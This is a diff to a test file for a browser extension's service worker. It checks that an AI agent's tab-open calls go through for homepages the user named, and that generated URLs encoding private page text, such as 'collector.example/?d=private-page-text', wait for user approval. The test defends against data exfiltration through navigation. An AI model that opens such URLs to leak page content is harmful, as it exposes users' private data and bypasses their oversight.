@@ -375,7 +375,7 @@ describe("service-worker browser orchestration", () => {
     });
   });
 
-  it("asks before opening an address the thread has not seen", async () => {
+  it("opens requested homepages in Full access and confirms generated destinations", async () => {
     const sessionData: Record<string, unknown> = {};
     const localData: Record<string, unknown> = {};
     const openTab = { id: 5, windowId: 1, index: 0, active: true, pinned: false, highlighted: true, incognito: false, selected: true, discarded: false, autoDiscardable: true, frozen: false, lastAccessed: Date.now(), groupId: -1, title: "Inbox", url: "https://example.com/inbox", status: "complete" } satisfies chrome.tabs.Tab;
@@ -387,7 +387,10 @@ describe("service-worker browser orchestration", () => {
       onDisconnect: { addListener: vi.fn() },
       postMessage: (message: NativeRequest) => {
         nativeRequests.push(message);
-        queueMicrotask(() => nativeMessageListener?.({ type: "response", id: message.id, ok: true, data: {} }));
+        queueMicrotask(() => nativeMessageListener?.({
+          type: "response", id: message.id, ok: true,
+          data: message.method === "chat.send" ? { turnId: "turn-open" } : {},
+        }));
       },
     };
     vi.stubGlobal("chrome", {
@@ -411,26 +414,57 @@ describe("service-worker browser orchestration", () => {
       sidePanel: { setPanelBehavior: vi.fn(async () => undefined) },
     });
     const { serviceWorkerTestHooks } = await import("../src/background/service-worker");
-    const open = (requestId: number, callId: string, url: string) => serviceWorkerTestHooks.handleDynamicToolCall({
+    const send = (threadId: string) => serviceWorkerTestHooks.routeRequest({
+      type: "CHAT_SEND",
+      requestId: crypto.randomUUID(),
+      clientMessageId: crypto.randomUUID(),
+      threadId,
+      text: "Find my YouTube channel and check public-info.example. Contact: test@email.example.",
+    });
+    const open = (requestId: number, callId: string, url: string, threadId = "thread-open") => serviceWorkerTestHooks.handleDynamicToolCall({
       requestId,
-      threadId: "thread-open",
+      threadId,
       turnId: "turn-open",
       callId,
       namespace: "tabs",
       tool: "open",
       arguments: { url },
     });
+    const readState = () => serviceWorkerTestHooks.routeRequest({
+      type: "BROWSER_STATE_READ", requestId: crypto.randomUUID(),
+    });
+
+    await send("thread-open");
 
     await open(1, "open-known", "https://example.com/inbox");
     expect(create).toHaveBeenCalledWith({ url: "https://example.com/inbox", active: false });
 
+    for (const [index, homepage] of ["https://www.youtube.com/", "https://public-info.example/"].entries()) {
+      await open(10 + index, `open-homepage-${index}`, homepage);
+      expect(create).toHaveBeenCalledWith({ url: homepage, active: false });
+    }
+    await expect(readState()).resolves.toMatchObject({ prompts: [] });
+
+    const generatedDestinations = [
+      "https://youtube.com/private-page-text",
+      "https://youtube.com/?d=private-page-text",
+      "https://private-page-text.youtube.com/",
+      "https://email.example/",
+    ];
+    for (const [index, url] of generatedDestinations.entries()) {
+      const callId = `open-generated-${index}`;
+      await open(20 + index, callId, url);
+      expect(create).not.toHaveBeenCalledWith(expect.objectContaining({ url }));
+      await expect(readState()).resolves.toMatchObject({
+        prompts: [expect.objectContaining({ type: "approval", data: expect.objectContaining({ callId, target: expect.objectContaining({ url }) }) })],
+      });
+      await serviceWorkerTestHooks.routeRequest({ type: "TOOL_DECISION", requestId: crypto.randomUUID(), callId, approved: false });
+    }
+
     const exfiltration = "https://collector.example/?d=private-page-text";
     await open(2, "open-unknown", exfiltration);
     expect(create).not.toHaveBeenCalledWith(expect.objectContaining({ url: exfiltration }));
-    await expect(serviceWorkerTestHooks.routeRequest({
-      type: "BROWSER_STATE_READ",
-      requestId: crypto.randomUUID(),
-    })).resolves.toMatchObject({
+    await expect(readState()).resolves.toMatchObject({
       prompts: [expect.objectContaining({
         type: "approval",
         data: expect.objectContaining({ callId: "open-unknown", title: "Open this page?", target: { label: "collector.example", url: exfiltration } }),
@@ -449,14 +483,13 @@ describe("service-worker browser orchestration", () => {
     expect(create).toHaveBeenCalledWith({ url: exfiltration, active: false });
 
     localData.codexSidebarBrowserPermissionMode = "ask";
-    await serviceWorkerTestHooks.handleDynamicToolCall({
-      requestId: 4,
-      threadId: "thread-other",
-      turnId: "turn-other",
-      callId: "open-other-thread",
-      namespace: "tabs",
-      tool: "open",
-      arguments: { url: exfiltration },
+    await send("thread-other");
+    await open(4, "open-homepage-ask", "https://www.youtube.com/", "thread-other");
+    await expect(readState()).resolves.toMatchObject({
+      prompts: [expect.objectContaining({
+        type: "approval",
+        data: expect.objectContaining({ callId: "open-homepage-ask", title: "Open this page?" }),
+      })],
     });
     expect(create).toHaveBeenCalledTimes(1);
   });
